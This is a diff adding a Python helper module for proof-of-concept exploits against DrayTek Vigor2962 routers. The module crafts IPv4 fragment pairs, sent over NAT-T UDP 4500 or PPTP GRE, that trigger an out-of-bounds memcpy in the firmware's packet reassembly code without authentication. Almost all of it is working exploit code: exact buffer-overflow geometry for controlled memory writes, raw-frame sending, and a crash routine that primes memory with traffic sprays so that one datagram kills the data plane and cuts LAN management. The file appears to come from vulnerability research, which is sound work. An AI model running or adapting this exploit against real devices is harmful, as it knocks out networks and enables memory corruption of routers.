@@ -1,0 +1,476 @@
+#!/usr/bin/env python3
+"""Shared helpers for the Vigor2962 MUSDK IPv4 fragment reassembly OOB PoCs.
+
+Target: DrayTek Vigor2962 firmware 4.4.6.4, MUSDK/dray_dpdk user-space data plane.
+The vulnerable operation is the destination-overflowing memcpy in
+M_ipv4_do_reassembly (0x4a30b0, memcpy call site 0x4a31d0).
+
+Two default-config WAN entry points reach the same rebuild function:
+  * natt - IPv4 proto 17, UDP dst port 4500 (NAT-T; no IPsec SA required)
+  * gre  - IPv4 proto 47 with GRE protocol 0x880b (PPTP GRE payload)
+
+No administrator session, VPN configuration, or PPTP session is required.
+Raw L2 frame injection requires root/CAP_NET_RAW on the WAN-side validation host.
+"""
+
+import argparse
+import os
+import random
+import socket
+import struct
+import subprocess
+import sys
+import threading
+import time
+
+DEFAULT_IFACE = "enp5s0"
+DEFAULT_DST_IP = "192.168.8.105"
+DEFAULT_SRC_IP = "192.168.8.102"
+DEFAULT_DST_MAC = "14:49:bc:a3:c4:a1"
+DEFAULT_SPRAY_SRC_IP = "192.168.8.160"
+ENTRY_PROTO = {"natt": 17, "gre": 47}
+
+# Buffer geometry observed on 4.4.6.4:
+#   buffer base=head, data_off=208, mbuf data room=0x880=2176
+#   first fragment IP header begins at head+208
+#   OOB begins immediately after the 2176-byte data room.
+DATA_OFF = 208
+DATA_ROOM = 0x880
+OOB_START = DATA_OFF + 20 + (DATA_ROOM - DATA_OFF - 20)  # 2176
+
+# Exact geometry used by each trigger mode.  All offsets are relative to head.
+GEOMETRY = {
+    "precise": {
+        "first_frame": 64,
+        "T1": 1964,
+        "second_offset": 1944,
+        "dest_off": 2172,
+        "oob_start": 2176,
+        "max_controlled_oob": 1462,
+        "note": "controlled OOB; L = N + 4; v5 = 130 + L; no uint16 wrap",
+    },
+    "maxlen": {
+        "first_frame": 1500,
+        "T1": 28,
+        "second_total": 65535,
+        "second_offset": 8,
+        "dest_off": 236,
+        "copy_end_off": 65751,
+        "memcpy_len": 65515,
+        "v5_wrapped": 1545,
+        "controlled_oob": 0,
+        "in_bounds_prefix": 1940,
+        "note": "maximum 16-bit memcpy length; OOB content is source OOB read",
+    },
+    "maxctrl": {
+        "first_frame": 1500,
+        "T1": 1580,
+        "second_total": 63995,
+        "second_offset": 1560,
+        "dest_off": 1788,
+        "copy_end_off": 65763,
+        "memcpy_len": 63975,
+        "v5_wrapped": 5,
+        "controlled_oob": 1078,
+        "in_bounds_prefix": 388,
+        "note": "maximum write reach; first 1078 OOB bytes controlled, rest source OOB read",
+    },
+    "large": {
+        "first_frame": 1500,
+        "T1": 1020,
+        "second_total": 64555,
+        "second_offset": 1000,
+        "dest_off": 1228,
+        "copy_end_off": 65763,
+        "memcpy_len": 64535,
+        "v5_wrapped": 565,
+        "controlled_oob": 518,
+        "in_bounds_prefix": 948,
+        "note": "historical wrap geometry; maximum write reach",
+    },
+}
+
+LAN_WORKER = r'''
+import socket, sys, time, threading
+dst = sys.argv[1]
+dur = float(sys.argv[2])
+nthreads = int(sys.argv[3])
+port = int(sys.argv[4])
+payload = b"Z" * 1400
+def worker():
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    t = time.time()
+    while time.time() - t < dur:
+        try:
+            s.sendto(payload, (dst, port))
+        except OSError:
+            pass
+ths = [threading.Thread(target=worker) for _ in range(nthreads)]
+for t in ths:
+    t.start()
+for t in ths:
+    t.join()
+'''
+
+
+def checksum(data: bytes) -> int:
+    if len(data) & 1:
+        data += b"\0"
+    total = sum(struct.unpack("!%dH" % (len(data) // 2), data))
+    while total >> 16:
+        total = (total & 0xffff) + (total >> 16)
+    return (~total) & 0xffff
+
+
+def mac_bytes(text: str) -> bytes:
+    return bytes.fromhex(text.replace(":", "").replace("-", ""))
+
+
+def interface_mac(iface: str) -> str:
+    path = f"/sys/class/net/{iface}/address"
+    try:
+        with open(path, "r", encoding="ascii") as f:
+            return f.read().strip()
+    except OSError as exc:
+        raise SystemExit(f"[-] Cannot read source MAC for {iface}: {exc}; pass --src-mac") from exc
+
+
+def build_ipv4(total: int, ident: int, frag: int, proto: int, payload: bytes,
+               src_ip: str, dst_ip: str) -> bytes:
+    hdr = struct.pack("!BBHHHBBH4s4s", 0x45, 0, total, ident, frag, 64, proto, 0,
+                      socket.inet_aton(src_ip), socket.inet_aton(dst_ip))
+    hdr = hdr[:10] + struct.pack("!H", checksum(hdr)) + hdr[12:]
+    return hdr + payload
+
+
+def enter_values(args):
+    if not args.src_mac:
+        args.src_mac = interface_mac(args.iface)
+    if not args.dst_mac:
+        raise SystemExit("[-] --dst-mac is required (target WAN MAC address)")
+    return mac_bytes(args.dst_mac), mac_bytes(args.src_mac)
+
+
+def ethernet(dst_mac: bytes, src_mac: bytes, payload: bytes) -> bytes:
+    return dst_mac + src_mac + b"\x08\x00" + payload
+
+
+def build_fragments(entry: str, mode: str, args, marker: str, ident: int):
+    """Build the two IPv4 fragments for one trigger datagram."""
+    if entry not in ENTRY_PROTO:
+        raise ValueError(f"unknown entry {entry}")
+    if mode not in GEOMETRY:
+        raise ValueError(f"unknown mode {mode}")
+    g = GEOMETRY[mode]
+    proto = ENTRY_PROTO[entry]
+    dmac, smac = enter_values(args)
+    payload_len = 1500 - 14 - 20
+
+    if mode == "precise":
+        first_frame = g["first_frame"]
+        first_payload_len = first_frame - 14 - 20
+        T1 = g["T1"]
+        first_end = T1 - 20
+        n = args.oob_len
+        if not 1 <= n <= g["max_controlled_oob"]:
+            raise ValueError(f"oob-len must be 1..{g['max_controlled_oob']} for precise mode")
+        L = 4 + n
+        if 20 + L > 1500:
+            raise ValueError("second fragment exceeds 1500-byte Ethernet frame")
+        marker_b = marker.encode()
+        if len(marker_b) > n:
+            raise ValueError("marker is longer than --oob-len")
+        oob = marker_b + b"E" * (n - len(marker_b))
+        second_payload = b"PAD!" + oob
+        second_total = 20 + L
+        v5 = (DATA_OFF + (first_frame - 14) + L - 128) & 0xffff
+        if v5 > 0x800:
+            raise ValueError(f"v5={v5} would be rejected (must be <= 0x800)")
+        if first_end + L > 0xffff:
+            raise ValueError("second fragment end wraps uint16")
+        dest_off = DATA_OFF + 20 + first_end
+        controlled_oob = n
+        frame1_payload_len = first_payload_len
+    else:
+        first_frame = g["first_frame"]
+        frame1_payload_len = payload_len
+        T1 = g["T1"]
+        first_end = T1 - 20
+        L = g["second_total"] - 20
+        second_total = g["second_total"]
+        if g["second_offset"] != first_end:
+            raise ValueError("internal geometry error: offset != first_end")
+        if first_end + L != (g["second_offset"] + L) & 0xffff:
+            raise ValueError("internal geometry error: collector completion mismatch")
+        if first_end + L > 0xffff:
+            raise ValueError("collector end would wrap uint16")
+        v5 = (DATA_OFF + (first_frame - 14) + L - 128) & 0xffff
+        if v5 > 0x800:
+            raise ValueError(f"v5={v5} would be rejected (must be <= 0x800)")
+        dest_off = DATA_OFF + T1
+        copy_end = dest_off + L
+        if copy_end != g["copy_end_off"]:
+            raise ValueError("internal geometry error: copy end mismatch")
+        marker_b = marker.encode()
+        src_oob_off = g["in_bounds_prefix"]
+        if mode == "maxlen":
+            # All OOB bytes come from the source OOB read; keep actual payload nonzero.
+            second_payload = b"C" * payload_len
+        else:
+            if marker_b and len(marker_b) > payload_len - src_oob_off:
+                raise ValueError("marker does not fit in the controlled OOB area")
+            second_payload = (b"C" * src_oob_off + marker_b +
+                              b"D" * (payload_len - src_oob_off - len(marker_b)))
+        controlled_oob = max(0, payload_len - src_oob_off)
+        if controlled_oob != g["controlled_oob"]:
+            raise ValueError("internal geometry error: controlled OOB mismatch")
+
+    # First fragment payload: NAT-T UDP/4500 header or GRE header 0x880b.
+    if entry == "natt":
+        if mode == "precise":
+            udp_len = frame1_payload_len
+        else:
+            udp_len = T1 - 20
+        if frame1_payload_len < 8:
+            raise ValueError("first fragment too short for UDP header")
+        first_payload = struct.pack("!HHHH", 4500, 4500, udp_len, 0) + b"A" * (frame1_payload_len - 8)
+    else:
+        if frame1_payload_len < 4:
+            raise ValueError("first fragment too short for GRE header")
+        first_payload = b"\x20\x01\x88\x0b" + b"A" * (frame1_payload_len - 4)
+
+    f1 = ethernet(dmac, smac, build_ipv4(T1, ident, 0x2000, proto, first_payload,
+                                         args.src_ip, args.dst_ip))
+    f2 = ethernet(dmac, smac, build_ipv4(second_total, ident, first_end // 8, proto,
+                                         second_payload, args.src_ip, args.dst_ip))
+    if len(f1) > 1514 or len(f2) > 1514:
+        raise ValueError("fragment frame exceeds Ethernet MTU")
+
+    info = {
+        "entry": entry,
+        "mode": mode,
+        "T1": T1,
+        "T2": second_total,
+        "offset": first_end,
+        "memcpy_len": L,
+        "dest_off": dest_off,
+        "oob_start": g.get("oob_start", OOB_START),
+        "copy_end_off": dest_off + L,
+        "v5_wrapped": v5,
+        "controlled_oob": controlled_oob,
+        "first_frame": len(f1),
+        "second_frame": len(f2),
+        "marker": marker,
+    }
+    return f1, f2, info
+
+
+def print_geometry(info):
+    print(f"[+] entry={info['entry']} mode={info['mode']} "
+          f"T1={info['T1']} T2={info['T2']} offset={info['offset']} "
+          f"memcpy_len={info['memcpy_len']} v5_wrapped={info['v5_wrapped']}")
+    print(f"[+] dest=head+{info['dest_off']} OOB_start=head+{info['oob_start']} "
+          f"copy_end=head+{info['copy_end_off']} controlled_oob={info['controlled_oob']}")
+    print(f"[+] marker={info['marker']!r} first_frame={info['first_frame']} "
+          f"second_frame={info['second_frame']}")
+
+
+def add_frame_args(p):
+    p.add_argument("iface", nargs="?", default=DEFAULT_IFACE,
+                   help="WAN-side raw Ethernet interface (default: enp5s0)")
+    p.add_argument("--src-ip", default=DEFAULT_SRC_IP, help="fragment source IPv4")
+    p.add_argument("--dst-ip", default=DEFAULT_DST_IP, help="target WAN IPv4")
+    p.add_argument("--dst-mac", default=DEFAULT_DST_MAC,
+                   help="target WAN MAC (replace for your device)")
+    p.add_argument("--src-mac", default=None,
+                   help="source MAC; defaults to the interface MAC")
+    p.add_argument("--ident", type=lambda x: int(x, 0), default=None,
+                   help="IPv4 identification (default: random)")
+    p.add_argument("--print-only", action="store_true",
+                   help="print frame geometry without sending")
+    return p
+
+
+def identity(args):
+    if args.ident is not None:
+        return args.ident & 0xffff
+    return random.getrandbits(16) | 1
+
+
+def send_pair(iface: str, f1: bytes, f2: bytes, gap: float = 0.001):
+    sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(3))
+    sock.bind((iface, 0))
+    sock.send(f1)
+    if gap:
+        time.sleep(gap)
+    sock.send(f2)
+    sock.close()
+
+
+def run_precise(entry: str):
+    parser = argparse.ArgumentParser(
+        description=f"Vigor2962 MUSDK {entry.upper()} entry: controlled precise OOB write")
+    add_frame_args(parser)
+    parser.add_argument("--oob-len", type=int, default=1462,
+                        help="fully controlled OOB bytes, 1..1462 (default: 1462)")
+    parser.add_argument("--marker", default=f"{entry.upper()}_OOB_START!")
+    args = parser.parse_args()
+    ident = identity(args)
+    f1, f2, info = build_fragments(entry, "precise", args, args.marker, ident)
+    print("[*] One IPv4 datagram, two fragments; controlled precise OOB geometry:")
+    print_geometry(info)
+    if args.print_only:
+        print("[*] --print-only: nothing sent")
+        return
+    send_pair(args.iface, f1, f2)
+    print("[+] Sent one controlled-precise OOB datagram")
+    print("[*] Use GDB at 0x4a31d0 to observe dest/src/len; OOB starts at head+2176")
+
+
+def run_max(entry: str):
+    parser = argparse.ArgumentParser(
+        description=f"Vigor2962 MUSDK {entry.upper()} entry: maximum uint16-wrap OOB write")
+    add_frame_args(parser)
+    parser.add_argument("--mode", choices=["maxlen", "maxctrl", "large"], default="maxctrl",
+                        help="maxlen: L=65515; maxctrl: max write reach; large: historical wrap")
+    parser.add_argument("--marker", default=f"{entry.upper()}_MAX_OOB!")
+    args = parser.parse_args()
+    ident = identity(args)
+    f1, f2, info = build_fragments(entry, args.mode, args, args.marker, ident)
+    print("[*] One IPv4 datagram, two fragments; uint16-wrap OOB geometry:")
+    print_geometry(info)
+    if args.print_only:
+        print("[*] --print-only: nothing sent")
+        return
+    send_pair(args.iface, f1, f2)
+    print("[+] Sent one uint16-wrap OOB datagram")
+    print("[*] A single idle datagram may only cause a transient WAN DoS; "
+          "use the crash script for the in-flight-TX single-datagram crash.")
+
+
+def sink_thread(port: int, seconds: float, stop: threading.Event, stats: dict):
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    s.bind(("0.0.0.0", port))
+    s.settimeout(0.2)
+    t0 = time.time()
+    while not stop.is_set() and time.time() - t0 < seconds:
+        try:
+            data, _ = s.recvfrom(65535)
+            stats["rx_pkts"] += 1
+            stats["rx_bytes"] += len(data)
+        except socket.timeout:
+            pass
+    s.close()
+
+
+def run_crash(entry: str):
+    parser = argparse.ArgumentParser(
+        description=f"Vigor2962 MUSDK {entry.upper()} entry: single-script, "
+                    f"single-OOB-datagram dray_dpdk crash")
+    add_frame_args(parser)
+    parser.add_argument("--mode", choices=["maxctrl", "maxlen", "large"], default="maxctrl",
+                        help="OOB trigger geometry (default: maxctrl, maximum write reach)")
+    parser.add_argument("--marker", default=f"MAX_{entry.upper()}_OOB!")
+    parser.add_argument("--trigger-src-ip", default=None,
+                        help="source IPv4 for the single OOB datagram (default: --src-ip)")
+    parser.add_argument("--spray-src-ip", default=DEFAULT_SPRAY_SRC_IP,
+                        help="source IPv4 for benign WAN RX ring-rotation frames")
+    parser.add_argument("--lan-netns", default="lancli",
+                        help="local netns holding the LAN-side client interface")
+    parser.add_argument("--lan-dst", default=DEFAULT_SRC_IP,
+                        help="WAN-side destination for normal LAN->WAN forwarding load")
+    parser.add_argument("--lan-port", type=int, default=9999)
+    parser.add_argument("--lan-duration", type=float, default=4.0)
+    parser.add_argument("--lan-threads", type=int, default=2)
+    parser.add_argument("--rx-spray", type=int, default=3000,
+                        help="benign WAN RX UDP frames used to rotate the RX ring")
+    parser.add_argument("--pre-delay", type=float, default=0.5)
+    parser.add_argument("--after-spray-delay", type=float, default=0.15)
+    parser.add_argument("--post-delay", type=float, default=1.5)
+    parser.add_argument("--no-lan-load", action="store_true",
+                        help="do not start the LAN-side load; run it externally instead")
+    parser.add_argument("--lan-python", default="python3")
+    args = parser.parse_args()
+    if args.trigger_src_ip is None:
+        args.trigger_src_ip = args.src_ip
+    trigger_src = args.trigger_src_ip
+    ident = identity(args)
+    # Use the trigger source IP for frame construction.
+    orig_src_ip = args.src_ip
+    args.src_ip = trigger_src
+    f1, f2, info = build_fragments(entry, args.mode, args, args.marker, ident)
+    args.src_ip = orig_src_ip
+    print("[*] Single-script crash plan:")
+    print_geometry(info)
+    print(f"[*] trigger_src_ip={trigger_src} spray_src_ip={args.spray_src_ip} "
+          f"rx_spray={args.rx_spray} lan_netns={args.lan_netns} "
+          f"lan_dst={args.lan_dst}:{args.lan_port} lan_threads={args.lan_threads}")
+    print("[*] In-flight TX mbufs are created by normal default-config LAN->WAN forwarding; "
+          "RX rotation makes the trigger's first-fragment mbuf adjacent to active TX mbufs.")
+    if args.print_only:
+        print("[*] --print-only: nothing sent, no LAN load started")
+        return
+
+    stats = {"rx_pkts": 0, "rx_bytes": 0}
+    stop = threading.Event()
+    st = None
+    lan = None
+    if not args.no_lan_load:
+        st = threading.Thread(target=sink_thread,
+                              args=(args.lan_port, args.lan_duration + 2, stop, stats),
+                              daemon=True)
+        st.start()
+        try:
+            lan = subprocess.Popen(
+                ["ip", "netns", "exec", args.lan_netns, args.lan_python, "-c", LAN_WORKER,
+                 args.lan_dst, str(args.lan_duration), str(args.lan_threads), str(args.lan_port)])
+        except FileNotFoundError:
+            print("[-] `ip` not found; cannot start LAN load. Use --no-lan-load and "
+                  "generate normal LAN->WAN load externally.")
+            raise SystemExit(2)
+        time.sleep(args.pre_delay)
+        if lan.poll() not in (None, 0):
+            print("[-] LAN load command exited early; check --lan-netns/--lan-dst. "
+                  "Use --no-lan-load for an external LAN traffic generator.")
+
+    sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(3))
+    sock.bind((args.iface, 0))
+    # A) Rotate the WAN RX ring with benign UDP frames (payload 'Q'), no OOB.
+    dmac, smac = enter_values(args)
+    q_payload = b"Q" * 1400
+    for i in range(args.rx_spray):
+        udp_len = 8 + len(q_payload)
+        udp = struct.pack("!HHHH", 40000 + (i % 20000), 40001, udp_len, 0) + q_payload
+        frame = ethernet(dmac, smac,
+                         build_ipv4(20 + udp_len, 0x6000 + (i & 0xfff), 0, 17,
+                                    udp, args.spray_src_ip, args.dst_ip))
+        try:
+            sock.send(frame)
+        except OSError:
+            pass
+    print(f"[+] WAN RX ring rotation: {args.rx_spray} benign UDP frames sent (payload 'Q')")
+    time.sleep(args.after_spray_delay)
+    # B) Send exactly ONE OOB datagram (two fragments).
+    sock.send(f1)
+    time.sleep(0.001)
+    sock.send(f2)
+    sock.close()
+    print(f"[+] Sent ONE OOB datagram mode={args.mode} ident=0x{ident:04x}")
+    time.sleep(args.post_delay)
+    stop.set()
+    if st is not None:
+        st.join(timeout=2)
+    if lan is not None:
+        try:
+            lan.wait(timeout=2)
+        except Exception:
+            pass
+    if not args.no_lan_load:
+        print(f"[+] LAN->WAN normal forwarded load received: "
+              f"{stats['rx_pkts']} packets / {stats['rx_bytes']} bytes")
+    print("[!] If the crash triggered, dray_dpdk dies with SIGSEGV at PC=0x7af300 "
+          "(ldrh w0,[x20,#18]) and LAN management goes down; recover with a power cycle.")
+
+
+__all__ = ["build_fragments", "run_precise", "run_max", "run_crash"]
